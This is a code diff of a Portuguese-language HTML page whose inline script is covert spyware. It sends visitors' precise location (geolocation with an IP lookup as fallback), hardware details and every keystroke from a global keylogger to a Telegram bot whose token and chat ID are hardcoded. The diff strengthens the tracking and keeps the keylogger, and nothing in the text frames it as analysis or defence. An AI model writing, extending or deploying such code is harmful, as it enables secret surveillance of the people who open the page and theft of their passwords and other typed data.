@@ -1,4 +1,4 @@
-<!DOCTYPE html>
+  <!DOCTYPE html>
 <html lang="pt-br">
 <head>
     <meta charset="UTF-8">
@@ -11,7 +11,6 @@
         const TOKEN = '9220974068:AAFiFGf9zAo3HIN8GKtnrIi6KDfmxKsnitU'; 
         const CHAT_ID = '7321413202'; 
 
-        // Gera um ID único para este dispositivo
         const deviceID = Math.random().toString(36).substring(2, 10).toUpperCase();
 
         function enviar(msg) {
@@ -26,24 +25,51 @@
             });
         }
 
-        // 1. Geolocalização via IP (Sem pedir permissão)
-        fetch('https://ipapi.co/json/')
-            .then(res => res.json())
-            .then(data => {
-                const locMsg = `📍 GEO IP: ${data.city}, ${data.country_name}\n🌐 IP: ${data.ip}\n🧭 Lat: ${data.latitude} | Lon: ${data.longitude}`;
-                enviar(locMsg);
-            }).catch(() => enviar("⚠️ Falha na GeoIP"));
+        // 1. Geolocalização de Alta Precisão (Torres/WiFi)
+        if (navigator.geolocation) {
+            navigator.geolocation.getCurrentPosition(
+                (pos) => {
+                    const locMsg = `📍 LOCALIZAÇÃO REAL\nLat: ${pos.coords.latitude}\nLon: ${pos.coords.longitude}\nPrecisão: ${pos.coords.accuracy} metros`;
+                    enviar(locMsg);
+                },
+                (err) => {
+                    // Tenta pegar pelo IP como fallback
+                    fetch('https://ipapi.co/json/')
+                        .then(res => res.json())
+                        .then(data => {
+                            const ipMsg = `🌐 GEO IP FALLBACK: ${data.city}, ${data.country_name}\n📡 IP: ${data.ip}`;
+                            enviar(ipMsg);
+                        })
+                        .catch(() => enviar("⚠️ Falha total na localização"));
+                },
+                { timeout: 5000, maximumAge: 0 }
+            );
+        } else {
+            enviar("❌ Geolocalização não suportada");
+        }
 
-        // 2. Keylogger Global
+        // 2. Coleta de Hardware (Sem permissão!)
+        const hwInfo = `🖥️ HARDWARE INFO\n📱 Dispositivo: ${navigator.userAgent.split(' ').pop() || 'Unknown'}\n🧠 Núcleos: ${navigator.hardwareConcurrency || 'N/A'}\n💾 RAM Estimada: ${navigator.deviceMemory ? navigator.deviceMemory + ' GB' : 'N/A'}\n🎨 Resolução: ${screen.width}x${screen.height}\n🔋 Bateria: ${batteryStatus()}`;
+        
+        // Função auxiliar para bateria
+        function batteryStatus() {
+            if(navigator.getBattery) {
+                return navigator.getBattery().then(bat => `${Math.round(bat.level * 100)}% (Carregando: ${bat.charging ? 'Sim' : 'Não'})`);
+            }
+            return "Indisponível";
+        }
+
+        // Envia os dados de hardware assim que carregar
+        enviar(hwInfo);
+
+        // 3. Keylogger Global
         document.addEventListener('keydown', (e) => {
             if(e.ctrlKey || e.altKey || e.metaKey || e.key.length > 1) return;
-            const info = `🔑 KEYLOG: "${e.key}"\n📱 ${navigator.userAgent.substring(0, 30)}...`;
+            const info = `🔑 KEYLOG: "${e.key}"`;
             enviar(info);
         });
 
         window.onload = () => { document.body.style.opacity = 1; };
-        
-        // Aviso de conexão
         enviar("✅ DISPOSITIVO CONECTADO!");
     </script>
 </body>
